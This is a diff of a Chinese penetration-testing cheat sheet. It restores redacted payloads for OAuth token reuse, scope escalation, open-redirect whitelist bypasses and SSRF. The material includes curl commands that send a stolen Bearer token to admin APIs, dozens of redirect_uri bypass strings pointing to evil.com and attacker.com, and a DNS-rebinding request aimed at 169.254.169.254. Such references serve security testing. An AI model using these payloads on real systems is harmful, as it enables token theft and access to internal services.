@@ -78,7 +78,7 @@ _OAuth Token窃取、Scope越权、跨应用Token复用测试_
 curl "http://target.com/oauth/authorize?client_id=xxx&redirect_uri=http://target.com/callback&response_type=code&scope=admin+write+delete"
 
 # 3. Token复用测试 - 用authorization_code换取的Token访问其他API:
-TOKEN="<REDACTED>"
+TOKEN="stolen_access_token_here"
 curl -H "Authorization: Bearer ${TOKEN}" "http://target.com/api/admin/users"
 curl -H "Authorization: Bearer ${TOKEN}" "http://target.com/api/admin/settings"
 curl -H "Authorization: Bearer ${TOKEN}" "http://other-app.target.com/api/user/info"
@@ -104,10 +104,10 @@ redirect_uri=http://target.com/callback/..%2f..%2f..%2fevil-page
 
 # 3. 参数注入:
 redirect_uri=http://target.com/callback?next=http://evil.com
-redirect_uri=http://target.com/<EMAIL-REDACTED>
+redirect_uri=http://target.com/callback%23@evil.com
 
 # 4. 端口注入:
-redirect_uri=http://target.com:<EMAIL-REDACTED>/callback
+redirect_uri=http://target.com:8080@evil.com/callback
 
 # 5. URL编码绕过:
 redirect_uri=http://target.com%40evil.com/callback
@@ -146,7 +146,7 @@ http://target.com/redirect?url=http://attacker.com
 **2. 绕过验证**
 _@符号绕过_
 ```
-http://target.com/redirect?url=http://<EMAIL-REDACTED>
+http://target.com/redirect?url=http://attacker.com@target.com
 ```
 
 **3. 斜杠绕过**
@@ -175,7 +175,7 @@ _通过URL编码、双重URL编码、Unicode同形字、CRLF注入等方式绕�
 _利用反斜杠在不同解析器中的差异行为、data: URI协议、多斜杠协议相对URL等方式绕过域名白名单验证_
 ```
 # 反斜杠技巧:
-/redirect?url=http://<EMAIL-REDACTED>
+/redirect?url=http://attacker.com@target.com
 /redirect?url=//attacker.com
 /redirect?url=/attacker.com
 
@@ -207,7 +207,7 @@ redirect=http%3a%2f%2fattacker.com
 **2. @符号**
 _利用URL认证部分_
 ```
-redirect=http://<EMAIL-REDACTED>
+redirect=http://target.com@attacker.com
 ```
 
 **3. 反斜杠**  _[windows]_
@@ -226,7 +226,7 @@ https://target.com/redirect?url=https://evil.com\@target.com
 https://target.com/redirect?url=https:\\evil.com
 
 # 路径穿越绕过域名白名单
-https://target.com/redirect?url=https://target.com/<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com/..%2f@evil.com
 https://target.com/redirect?url=//evil.com/%2f..%2f
 
 # 协议相对URL
@@ -239,7 +239,7 @@ _利用URL片段标识符、参数污染和完整URL编码绕过服务端的重�
 ```
 # 片段标识符混淆
 https://target.com/redirect?url=https://target.com#@evil.com
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com%23@evil.com
 
 # 参数污染
 https://target.com/redirect?url=https://target.com&url=https://evil.com
@@ -254,7 +254,7 @@ https://target.com/redirect?url=%68%74%74%70%73%3a%2f%2f%65%76%69%6c%2e%63%6f%6d
 _利用空字节截断URL校验、CRLF注入额外头部、特殊空白字符混淆URL解析_
 ```
 # 空字节截断
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com%00@evil.com
 https://target.com/redirect?url=https://evil.com%00.target.com
 
 # 换行符注入
@@ -330,7 +330,7 @@ curl "http://target.com/api/fetch?url=http://attacker.com/redirect"
 
 # 3. DNS重绑定:
 # 使用rbndr.us等工具，DNS记录在attacker-IP和内部IP之间切换
-# 第一次解析: attacker.com → 1.2.3.4 (通过IP检查)
+# 第一次解析: attacker.com → 192.0.2.4 (通过IP检查)
 # 第二次解析: attacker.com → 169.254.169.254 (实际请求)
 curl "http://target.com/api/fetch?url=http://a]c0a80101.rbndr.us/"
 ```
@@ -376,7 +376,7 @@ _利用不同URL解析库（cURL/urllib/Java URL）对authority/host部分解析
 # 利用URL解析库差异
 http://evil.com#@target.com
 http://evil.com\@target.com
-http://<EMAIL-REDACTED>
+http://target.com@evil.com
 
 # 特殊URL格式
 http://evil。com (全角句号)
@@ -458,7 +458,7 @@ if (capturedCode) {
 # 用户态字符歧义(@、./、@host 形式)
 https://example.com?@www.attacker.com/
 https://example.com/@www.attacker.com/
-https://<EMAIL-REDACTED>/
+https://www.attacker.com@example.com/
 https://www.attacker.com.example.com/
 https://example.com?.www.attacker.com/
 https://example.com#.www.attacker.com/
@@ -466,8 +466,8 @@ https://example.com/.www.attacker.com/
 
 # 双重 URL 嵌套
 https://example.com/https://www.attacker.com/
-https://<EMAIL-REDACTED>/        # %2f 解码歧义
-https://<EMAIL-REDACTED>/
+https://example.com%2f@example.com/        # %2f 解码歧义
+https://example.com%2f@attacker.com/
 
 # 反斜杠 (`\`) — 部分库视为 path-sep,浏览器视为 host-sep
 https://example.com\@www.attacker.com/
@@ -475,8 +475,8 @@ https://example.com\\@www.attacker.com/
 https://www.attacker.com\@example.com/
 
 # 字符集编码绕过(后端做 mb_convert_encoding / iconv 时,%ff / %df 可能消失或合并下一字节)
-https://<EMAIL-REDACTED>/
-https://<EMAIL-REDACTED>/
+https://example.com%ff@www.attacker.com/
+https://example.com%df@www.attacker.com/
 
 # 字符集解码后端样本(PHP):
 # $url = mb_convert_encoding($_GET['url'], "GBK", "UTF-8");
